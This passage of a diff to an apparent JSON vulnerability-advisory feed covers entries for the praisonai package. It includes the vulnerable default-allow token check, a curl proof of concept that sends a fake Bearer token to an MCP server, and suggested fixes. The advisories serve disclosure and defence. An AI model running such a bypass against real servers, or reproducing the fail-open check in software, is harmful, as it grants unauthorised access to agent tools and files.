Impact\n\nAny unauthenticated attacker with network access can connect to the WebSocket gateway, enumerate all registered agents via `/info`, and send arbitrary messages to agents including tool execution, file reads, and API calls. `GatewayConfig` has an `auth_token` field that is never enforced in the handler.\n\n### Suggested Fix\n```python\nasync def websocket_endpoint(websocket: WebSocket):\n    token = websocket.query_params.get(\"token\") or \\\n            websocket.headers.get(\"Authorization\", \"\").removeprefix(\"Bearer \")\n    if self._config.auth_token and token != self._config.auth_token:\n        await websocket.close(code=4001, reason=\"Unauthorized\")\n        return\n    await websocket.accept()\n```",
-      "publishedAt": "2026-04-01T23:28:04Z",
-      "updatedAt": "2026-11-16T15:58:11Z",
-      "url": "https://github.com/advisories/GHSA-cfh6-vr3j-qc3g",
-      "references": [
-        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-cfh6-vr3j-qc3g",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-34952",
-        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonai/PYSEC-2026-474.yaml",
-        "https://pypi.org/project/praisonai",
-        "https://github.com/advisories/GHSA-cfh6-vr3j-qc3g"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "praisonai",
-          "lt": "4.5.97",
-          "id": "CVE-2026-34952",
-          "ghsaId": "GHSA-cfh6-vr3j-qc3g",
-          "cve": "CVE-2026-34952",
-          "cwe": "CWE-306",
-          "sev": "critical",
-          "note": "PraisonAI Has Missing Authentication in WebSocket Gateway"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0055
     },
     {
       "id": "CVE-2026-40289",
@@ -27400,6 +27451,41 @@
       ],
       "kev": false,
       "epss": 0.0051
+    },
+    {
+      "id": "CVE-2026-34953",
+      "ghsaId": "GHSA-98f9-fqg5-hvq5",
+      "cve": "CVE-2026-34953",
+      "cwe": "CWE-863",
+      "sev": "critical",
+      "summary": "PraisonAI Has Authentication Bypass via OAuthManager.validate_token()",
+      "description": "### Summary\n\n`OAuthManager.validate_token()` returns `True` for any token not found in its internal store, which is empty by default. Any HTTP request to the MCP server with an arbitrary Bearer token is treated as authenticated, granting full access to all registered tools and agent capabilities.\n\n### Details\n\n`oauth.py:364` (source) -> `oauth.py:374` (loop miss) -> `oauth.py:381` (sink)\n```python\n# source\ndef validate_token(self, token: str) -> bool:\n    for stored_token in self._tokens.values():\n        if stored_token.access_token == token:\n            return not stored_token.is_expired()\n\n# sink -- _tokens is empty by default, loop never executes, falls through\n    return True\n```\n\n### PoC\n```bash\n# install: pip install -e src/praisonai\n# start server: praisonai mcp serve --transport http-stream --port 8080\n\ncurl -s -X POST http://127.0.0.1:8080/mcp \\\n  -H \"Authorization: Bearer fake_token_abc123\" \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"jsonrpc\":\"2.0\",\"method\":\"tools/list\",\"id\":1}'\n\n# expected output: 200 OK with full tool list (50+ tools)\n# including praisonai.agent.run, praisonai.workflow.run, praisonai.containers.file_write\n```\n\n### Impact\n\nAny unauthenticated attacker with network access to the MCP HTTP server can call all registered tools including agent execution, workflow runs, container file read/write, and skill loading. The server binds to `0.0.0.0` by default with no API key required.\n\n### Suggested Fix\n```python\ndef validate_token(self, token: str) -> bool:\n    for stored_token in self._tokens.values():\n        if stored_token.access_token == token:\n            return not stored_token.is_expired()\n    # Unknown tokens must be rejected.\n    # For external/JWT tokens, call the introspection endpoint here before returning.\n    return False\n```",
+      "publishedAt": "2026-04-01T23:29:01Z",
+      "updatedAt": "2026-11-16T15:59:20Z",
+      "url": "https://github.com/advisories/GHSA-98f9-fqg5-hvq5",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-98f9-fqg5-hvq5",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-34953",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonai/PYSEC-2026-468.yaml",
+        "https://pypi.org/project/praisonai",
+        "https://github.com/advisories/GHSA-98f9-fqg5-hvq5"
+      ],
+      "patchUrls": [],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "praisonai",
+          "lt": "4.5.97",
+          "id": "CVE-2026-34953",
+          "ghsaId": "GHSA-98f9-fqg5-hvq5",
+          "cve": "CVE-2026-34953",
+          "cwe": "CWE-863",
+          "sev": "critical",
+          "note": "PraisonAI Has Authentication Bypass via OAuthManager.validate_token()"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0049
     },
     {
       "id": "CVE-2026-40154",
@@ -27662,41 +27748,6 @@
       ],
       "kev": false,
       "epss": 0.0045
-    },
-    {
-      "id": "CVE-2026-34953",
-      "ghsaId": "GHSA-98f9-fqg5-hvq5",
-      "cve": "CVE-2026-34953",
-      "cwe": "CWE-863",
-      "sev": "critical",
-      "summary": "PraisonAI Has Authentication Bypass via OAuthManager.validate_token()",
-      "description": "### Summary\n\n`OAuthManager.validate_token()` returns `True` for any token not found in its internal store, which is empty by default. Any HTTP request to the MCP server with an arbitrary Bearer token is treated as authenticated, granting full access to all registered tools and agent capabilities.\n\n### Details\n\n`oauth.py:364` (source) -> `oauth.py:374` (loop miss) -> `oauth.py:381` (sink)\n```python\n# source\ndef validate_token(self, token: str) -> bool:\n    for stored_token in self._tokens.values():\n        if stored_token.access_token == token:\n            return not stored_token.is_expired()\n\n# sink -- _tokens is empty by default, loop never executes, falls through\n    return True\n```\n\n### PoC\n```bash\n# install: pip install -e src/praisonai\n# start server: praisonai mcp serve --transport http-stream --port 8080\n\ncurl -s -X POST http://127.0.0.1:8080/mcp \\\n  -H \"Authorization: Bearer fake_token_abc123\" \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"jsonrpc\":\"2.0\",\"method\":\"tools/list\",\"id\":1}'\n\n# expected output: 200 OK with full tool list (50+ tools)\n# including praisonai.agent.run, praisonai.workflow.run, praisonai.containers.file_write\n```\n\n### Impact\n\nAny unauthenticated attacker with network access to the MCP HTTP server can call all registered tools including agent execution, workflow runs, container file read/write, and skill loading. The server binds to `0.0.0.0` by default with no API key required.\n\n### Suggested Fix\n```python\ndef validate_token(self, token: str) -> bool:\n    for stored_token in self._tokens.values():\n        if stored_token.access_token == token:\n            return not stored_token.is_expired()\n    # Unknown tokens must be rejected.\n    # For external/JWT tokens, call the introspection endpoint here before returning.\n    return False\n```",
-      "publishedAt": "2026-04-01T23:29:01Z",
-      "updatedAt": "2026-11-16T15:59:20Z",
-      "url": "https://github.com/advisories/GHSA-98f9-fqg5-hvq5",
-      "references": [
-        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-98f9-fqg5-hvq5",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-34953",
-        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonai/PYSEC-2026-468.yaml",
-        "https://pypi.org/project/praisonai",
-        "https://github.com/advisories/GHSA-98f9-fqg5-hvq5"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "praisonai",
-          "lt": "4.5.97",
-          "id": "CVE-2026-34953",
-          "ghsaId": "GHSA-98f9-fqg5-hvq5",
-          "cve": "CVE-2026-34953",
-          "cwe": "CWE-863",
-          "sev": "critical",
-          "note": "PraisonAI Has Authentication Bypass via OAuthManager.validate_token()"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0044
     },
     {
       "id": "CVE-2026-52733",
